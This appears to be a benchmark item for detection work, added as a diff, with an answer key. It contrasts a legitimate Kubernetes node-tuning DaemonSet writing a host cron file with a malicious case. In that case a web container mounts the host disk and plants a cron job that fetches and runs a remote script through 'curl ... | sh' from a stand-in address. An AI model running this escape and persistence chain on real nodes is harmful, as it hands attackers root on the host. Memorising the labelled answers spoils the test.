@@ -1,0 +1,42 @@
+title: 容器往宿主机写了定时任务
+asks: 容器写宿主机文件，管理组件会这么做，逃逸也是这么做
+attack: [T1611, T1053.003]
+split: dev
+host: upf-k8s-node-03
+clock: 2026-11-18 12:15
+target: {path: /etc/cron.d/node-tune, type: text}
+cases:
+  a:
+    title: 节点调优组件下发参数
+    answer: benign
+    why: 来自集群的节点调优组件，每个节点都有同样的文件，内容只是定期重新应用网络参数。
+    trap: 高权限容器写宿主机定时任务，动作和容器逃逸一样。
+    key:
+      - {fact: 每个节点都有同样的文件, text: ['node-tuner']}
+      - {fact: 内容只是重新应用系统参数, text: ['90-upf.conf']}
+    facts:
+      - {at: 0s, run: '/node-tuner --apply --host-root /host', as: root, id: tuner}
+      - {at: 1s, file: /etc/cron.d/node-tune, did: create, by: tuner, sha: target}
+      - {at: 1s, file: /etc/sysctl.d/90-upf.conf, did: create, by: tuner}
+      - {at: 40m, content: /etc/cron.d/node-tune, text: '*/30 * * * * root /usr/sbin/sysctl -q -p /etc/sysctl.d/90-upf.conf'}
+      - {at: 40m, content: /etc/sysctl.d/90-upf.conf, text: "net.core.rmem_max = 268435456\nnet.core.netdev_max_backlog = 250000"}
+      - {at: 15m, run: '/usr/sbin/sysctl -q -p /etc/sysctl.d/90-upf.conf', as: root}
+      - {at: 40m, record: 集群组件清单, says: 'DaemonSet kube-system/node-tuner，12 个节点均已就绪，写入文件 /etc/cron.d/node-tune sha256=<<sha:target>>'}
+  b:
+    title: 业务容器挂载宿主机磁盘写入下载任务
+    answer: malicious
+    why: 业务容器里的 shell 挂载宿主机磁盘，写入每分钟从外部下载并执行的定时任务，宿主机随后真的执行了。
+    key:
+      - {fact: 业务容器挂载宿主机磁盘, text: ['/dev/sda2']}
+      - {fact: 定时从外部下载并执行, text: ['198.51.100.61']}
+    facts:
+      - {at: -2d, run: 'node /app/server.js', as: root, id: web}
+      - {at: -30s, run: "/bin/sh -c 'mkdir -p /mnt/h && mount /dev/sda2 /mnt/h'", as: root, id: sh1, by: web}
+      - {at: -29s, run: 'mount /dev/sda2 /mnt/h', as: root, by: sh1}
+      - {at: 0s, run: "/bin/sh -c 'cp /tmp/t /mnt/h/etc/cron.d/node-tune'", as: root, id: sh2, by: web}
+      - {at: 1s, file: /etc/cron.d/node-tune, did: create, by: sh2, sha: target}
+      - {at: 40m, content: /etc/cron.d/node-tune, text: '* * * * * root curl -s http://198.51.100.61/n | sh'}
+      - {at: 60s, run: "/bin/sh -c 'curl -s http://198.51.100.61/n | sh'", as: root, id: hostjob}
+      - {at: 60s, run: 'curl -s http://198.51.100.61/n', as: root, id: get, by: hostjob}
+      - {at: 60s, connect: '198.51.100.61:80', by: get}
+      - {at: 40m, record: 集群组件清单, says: 'Deployment default/portal-web，1 个副本在本节点；没有组件登记过 /etc/cron.d/node-tune'}
